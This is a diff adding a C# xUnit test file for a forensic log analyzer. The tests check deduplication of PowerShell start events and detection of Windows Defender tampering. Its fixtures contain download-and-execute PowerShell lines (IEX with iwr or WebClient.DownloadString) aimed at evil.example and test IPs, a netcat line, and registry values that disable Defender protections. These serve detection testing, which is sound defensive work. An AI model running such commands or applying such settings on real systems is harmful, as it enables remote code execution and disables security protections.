@@ -1,0 +1,144 @@
+using LogAnalyzer.Dfir.Analysis;
+using LogAnalyzer.Dfir.Model;
+using Xunit;
+using static LogAnalyzer.Dfir.Tests.W11;
+
+namespace LogAnalyzer.Dfir.Tests;
+
+/// <summary>
+/// Customer run 2026-12-22 on a clean Windows: 247 findings, most of them the same facts repeated 50-140 times. One fact is told once, with the count;
+/// something that differs in substance is never merged into it.
+/// </summary>
+public class SameFactOnceTests
+{
+    private const string Classic = "Windows PowerShell";
+
+    private static string B64(string s) => Convert.ToBase64String(System.Text.Encoding.Unicode.GetBytes(s));
+
+    private static TimelineEvent Start(double minute, string hostApp) =>
+        Ev(Classic, 400, minute, "", ("Data2", "\tHostName=ConsoleHost\n\tHostApplication=" + hostApp + "\n\tEngineVersion=5.1\n"));
+
+    /// <summary>The shape of the real management command: only the GUIDs of two temporary files change.</summary>
+    private static string Winrm(Guid a, Guid b, string dest = @"c:\Windows\Temp\packer-ps-env-vars-") =>
+        "$tmp_file_path = [System.IO.Path]::GetFullPath(\"$env:TEMP\\winrmcp-" + a + ".tmp\")\n$dest_file_path = [System.IO.Path]::GetFullPath(\"" + dest + b + ".ps1\")\n" +
+        "$b = [System.Convert]::FromBase64String($line)";
+
+    private static string Cmd(string script, string switches = "-EncodedCommand ") => "powershell.exe " + switches + B64(script);
+
+    private static List<Finding> CmdFindings(params TimelineEvent[] e) => Correlation.Run(e).Where(x => x.RuleId == "PS-CMDLINE-SUSPICIOUS").ToList();
+
+    [Fact]
+    public void Starts_that_differ_only_by_temporary_file_names_are_one_finding_with_count_times_variants_and_bounded_references()
+    {
+        var events = Enumerable.Range(0, 139).Select(i => Start(i, Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid())))).ToArray();
+        var f = Assert.Single(CmdFindings(events));
+        Assert.Contains("de 139 de ori", f.Description);
+        Assert.Contains("139 de variante", f.Description);
+        Assert.Equal(20, f.SupportingEvidence.Count);
+        Assert.Equal(events[0].Locator, f.SupportingEvidence[0].Locator);
+        Assert.Equal(events[^1].Locator, f.SupportingEvidence[^1].Locator);
+        Assert.Equal((events[0].Time.Utc, events[^1].Time.Utc), (f.FirstSeenUtc, f.LastSeenUtc));
+    }
+
+    [Fact]
+    public void An_attackers_start_among_the_management_ones_stays_visible()
+    {
+        var ok = Enumerable.Range(0, 30).Select(i => Start(i, Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid())))).ToList();
+        foreach (var odd in new[]
+        {
+            Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid()), "-WindowStyle Hidden -EncodedCommand "),                         // another switch
+            Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid(), @"c:\Users\Public\")),                                             // another destination
+            Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid()) + "\nIEX (iwr http://198.51.100.7/a)"),                            // another decoded payload
+            Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid()) + "\n# " + new string('x', 3000) + "\nIEX (iwr http://evil.example/b)"),   // differs only after 2000 characters
+        })
+            Assert.Equal(2, CmdFindings([.. ok, Start(99, odd)]).Count);
+        // and two URLs that differ only by a GUID are two payloads
+        var url = (string id) => Start(1, Cmd("IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/" + id + "')"));
+        Assert.Equal(2, CmdFindings(url(Guid.NewGuid().ToString()), url(Guid.NewGuid().ToString())).Count);
+    }
+
+    [Theory]
+    [InlineData(@"%TEMP%\tmp1A2B.tmp", @"%TEMP%\tmpFFFF.tmp", true)]
+    [InlineData(@"c:\windows\temp\k3jd9fsa.x2p", @"c:\windows\temp\p0qmz71b.aaq", false)]   // the extension is part of the command
+    [InlineData(@"c:\windows\temp\k3jd9fsa.x2p", @"c:\windows\temp\p0qmz71b.x2p", true)]
+    [InlineData(@"c:\windows\temp\payload1.exe", @"c:\windows\temp\payload2.exe", false)]
+    [InlineData(@"c:\tools\tmp1A2B.tmp", @"c:\tools\tmpFFFF.tmp", false)]
+    [InlineData("schtasks /run /tn x-11111111-2222-3333-4444-555555555555", "schtasks /run /tn x-99999999-2222-3333-4444-555555555555", true)]
+    [InlineData("[Type]::GetTypeFromCLSID('11111111-2222-3333-4444-555555555555')", "[Type]::GetTypeFromCLSID('99999999-2222-3333-4444-555555555555')", false)]
+    [InlineData("iwr 11111111-2222-3333-4444-555555555555.evil.example", "iwr 99999999-2222-3333-4444-555555555555.evil.example", false)]
+    [InlineData(@"\\srv\share\11111111-2222-3333-4444-555555555555.ps1", @"\\srv\share\99999999-2222-3333-4444-555555555555.ps1", false)]
+    [InlineData("nc 198.51.100.7 4444", "nc 198.51.100.8 4444", false)]
+    [InlineData("x FromBase64String('QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVo=')", "x FromBase64String('qujdrevgr0hjsktmtu5puffsu1rvvldyWVo=')", false)]
+    public void Only_GUIDs_and_random_temporary_names_are_ignored_in_the_key(string a, string b, bool same) =>
+        Assert.Equal(same, GroupKeys.Command(a) == GroupKeys.Command(b));
+
+    [Fact]
+    public void Two_accounts_are_two_findings()
+    {
+        var a = Start(0, Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid())));
+        var other = Start(1, Cmd(Winrm(Guid.NewGuid(), Guid.NewGuid())));
+        var b = new TimelineEvent { Time = other.Time, Source = other.Source, EventId = other.EventId, EvidenceId = other.EvidenceId, Locator = other.Locator, Fields = other.Fields, Summary = other.Summary, User = "intrus" };
+        Assert.Equal(2, CmdFindings(a, b).Count);
+    }
+
+    [Fact]
+    public void Repeated_history_lines_are_one_finding_and_a_different_address_another()
+    {
+        var line = (int n, string url) => Row("PsReadLineHistory", n, f: [("Command", ""), ("RawLine", $"IEX (New-Object Net.WebClient).DownloadString('{url}')"), ("Line", n.ToString()), ("Profile", "user")]);
+        var events = Enumerable.Range(1, 8).Select(i => line(i, "http://198.51.100.7/a")).Append(line(9, "http://198.51.100.8/a"))
+            .Select(e => new TimelineEvent { Time = e.Time, Source = e.Source, EventId = "Command", EvidenceId = e.EvidenceId, Locator = e.Locator, Fields = e.Fields, Summary = e.Summary }).ToArray();
+        var found = Correlation.Run(events).Where(x => x.RuleId == "PS-HISTORY-SUSPICIOUS").ToList();
+        Assert.Equal(2, found.Count);
+        Assert.Contains(found, x => x.Description.Contains("de 8 ori") && x.SupportingEvidence.Count == 8);
+    }
+
+    private const string Defender = "Microsoft-Windows-Windows Defender/Operational";
+    private const string Root = @"HKLM\SOFTWARE\Microsoft\Windows Defender\";
+
+    /// <summary>Direction of every value the DEF-TAMPER list names (Microsoft's documentation of Set-MpPreference / the policy CSP). Unknown direction = not a weakening.</summary>
+    [Theory]
+    [InlineData(@"Exclusions\Paths\C:\Tools = 0x0", true)]
+    [InlineData(@"Exclusions\Extensions\.exe = 0x0", true)]
+    [InlineData(@"Exclusions\Processes\x.exe = 0x0", true)]
+    [InlineData(@"Exclusions\DisableAutoExclusions = 0x1", false)]   // 1 turns the automatic server-role exclusions OFF: stricter
+    [InlineData(@"Exclusions\DisableAutoExclusions = 0x0", false)]
+    [InlineData(@"Real-Time Protection\DisableRealtimeMonitoring = 0x1", true)]
+    [InlineData(@"Real-Time Protection\DisableRealtimeMonitoring = 0x0", false)]
+    [InlineData(@"Real-Time Protection\DisableBehaviorMonitoring = 0x1", true)]
+    [InlineData(@"Real-Time Protection\DisableIOAVProtection = 0x1", true)]
+    [InlineData(@"Real-Time Protection\DisableScriptScanning = 0x1", true)]
+    [InlineData(@"Real-Time Protection\DisableOnAccessProtection = 0x1", true)]
+    [InlineData(@"DisableAntiSpyware = 0x1", true)]
+    [InlineData(@"DisableAntiVirus = 0x1", true)]
+    [InlineData(@"DisableAntiVirus = 0x0", false)]
+    [InlineData(@"SpyNet\DisableBlockAtFirstSeen = 0x1", true)]
+    [InlineData(@"Scan\DisableArchiveScanning = 0x1", true)]
+    [InlineData(@"Features\TamperProtection = 0x4", true)]
+    [InlineData(@"Features\TamperProtection = 0x5", false)]
+    [InlineData(@"SpyNet\SpynetReporting = 0x0", true)]
+    [InlineData(@"SpyNet\SpynetReporting = 0x2", false)]
+    public void Only_a_value_that_weakens_Defender_is_tampering(string value, bool weakens) =>
+        Assert.Equal(weakens, Correlation.Run([Ev(Defender, 5007, 0, "", ("New Value", Root + value))]).Any(x => x.RuleId == "DEF-TAMPER"));
+
+    [Fact]
+    public void Drives_folders_extensions_and_programs_excluded_are_named_by_their_own_words()
+    {
+        TimelineEvent V(string v) => Ev(Defender, 5007, 0, "", ("New Value", Root + v));
+        var f = Assert.Single(Correlation.Run([V(@"Exclusions\DisableAutoExclusions = 0x1"), V(@"Exclusions\Paths\C:\ = 0x0"), V(@"Exclusions\Paths\D:\ = 0x0"),
+            V(@"Exclusions\Paths\E:\lab = 0x0"), V(@"Exclusions\Extensions\.tmp = 0x0"), V(@"Exclusions\Processes\x.exe = 0x0")]), x => x.RuleId == "DEF-TAMPER");
+        Assert.Contains("discurile C: și D: (un disc întreg", f.PlainWhat);
+        Assert.Contains(@"folderul „E:\lab”", f.PlainWhat);
+        Assert.Contains("extensia „.tmp”", f.PlainWhat);
+        Assert.Contains("programul „x.exe”", f.PlainWhat);
+        Assert.DoesNotContain("DisableAutoExclusions", f.Description);
+    }
+
+    [Fact]
+    public void The_incident_chain_tells_UTC_and_a_repeated_step_once()
+    {
+        Finding S(double m, string title) => Other("X", Severity.High, m, description: title);
+        var steps = new[] { S(0, "a"), S(1, "a"), S(2, "a") };
+        var text = Correlation.ChainSteps(steps);
+        Assert.Matches(@"^\[\d\d:\d\d UTC\] .* \(3 ori, ultima la \d\d:\d\d UTC\)$", text);
+    }
+}
